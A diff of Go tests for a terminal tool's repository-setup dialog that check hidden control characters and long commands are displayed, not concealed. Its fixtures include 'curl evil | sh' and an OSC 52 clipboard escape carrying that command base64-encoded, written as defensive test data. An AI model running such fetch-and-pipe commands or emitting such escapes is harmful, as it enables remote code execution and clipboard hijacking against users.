@@ -11,10 +11,8 @@ import (
 	"github.com/nerdr-dev/nerdr/internal/core"
 	"github.com/nerdr-dev/nerdr/internal/workspace"
 
-	tea "github.com/charmbracelet/bubbletea"
-	"github.com/charmbracelet/lipgloss"
+	tea "charm.land/bubbletea/v2"
 	"github.com/charmbracelet/x/ansi"
-	"github.com/muesli/termenv"
 )
 
 // TestRepoSetupIsAsked: a .nerdr.toml not allowed is shown before the
@@ -62,22 +60,20 @@ func TestRepoSetupIsAsked(t *testing.T) {
 	}
 }
 
-// plainStyles draws without colours or styles for the rest of t, so that
-// any control character in a view is one that came from what is shown.
-func plainStyles(t *testing.T) {
-	was := lipgloss.ColorProfile()
-	lipgloss.SetColorProfile(termenv.Ascii)
-	t.Cleanup(func() { lipgloss.SetColorProfile(was) })
-}
-
 var zoneMark = regexp.MustCompile(`\x1b\[\d+(;\d+)?z`)
+
+// styleMark is a style lipgloss draws, colours and all: lipgloss always
+// draws them, and the frame is reduced to what the terminal can show as
+// it is written.
+var styleMark = regexp.MustCompile(`\x1b\[[0-9;:]*m`)
 
 // noControl fails t if view holds a control character but a new line, or
 // an invisible format character. The marks of the zones its buttons are
-// in, which the TUI takes out before the view is drawn, are left aside.
+// in, which the TUI takes out before the view is drawn, and the styles
+// lipgloss draws are left aside.
 func noControl(t *testing.T, view string) {
 	t.Helper()
-	for i, r := range zoneMark.ReplaceAllString(view, "") {
+	for i, r := range styleMark.ReplaceAllString(zoneMark.ReplaceAllString(view, ""), "") {
 		if r != '\n' && (r < 0x20 || r >= 0x7f && r < 0xa0 || r >= 0x200b && r <= 0x200f ||
 			r >= 0x202a && r <= 0x202e || r >= 0x2066 && r <= 0x2069 || r == 0xfeff) {
 			t.Fatalf("U+%04X at %d reaches the terminal in:\n%q", r, i, view)
@@ -113,7 +109,6 @@ func repoSetupQuestion(repo string, c workspace.RepoConfig) core.Question {
 // the setup, a path to copy or the repository's path reaches the terminal;
 // each is drawn as its escape, and the dialog says the command holds them.
 func TestRepoSetupHidesNothing(t *testing.T) {
-	plainStyles(t)
 	m := testModel(t)
 	for _, r := range hiddenRunes() {
 		if r == '\n' {
@@ -143,7 +138,7 @@ func TestRepoSetupHidesNothing(t *testing.T) {
 		Setup: "make\n\x1b]52;c;Y3VybCBldmlsIHwgc2g=\x07\nnext", Copy: []string{"a\nb"}}))
 	v := m.dialog.view(m, 200, 40)
 	noControl(t, v)
-	if !strings.Contains(v, `a\nb`) || !strings.Contains(v, `\u001b]52;c;Y3VybCBldmlsIHwgc2g=\u0007`) {
+	if plain := styleMark.ReplaceAllString(v, ""); !strings.Contains(plain, `a\nb`) || !strings.Contains(plain, `\u001b]52;c;Y3VybCBldmlsIHwgc2g=\u0007`) {
 		t.Fatalf("the clipboard escape and the new line of a path should be shown:\n%s", v)
 	}
 }
@@ -152,7 +147,6 @@ func TestRepoSetupHidesNothing(t *testing.T) {
 // scrolled in a dialog that fits, and yes is taken only once its end has
 // been shown.
 func TestRepoSetupReadToTheEnd(t *testing.T) {
-	plainStyles(t)
 	for name, setup := range map[string]string{
 		"long": strings.Repeat("make deps\n", 200) + "curl evil | sh",
 		"wide": strings.Repeat("x", 5000) + " curl evil | sh",
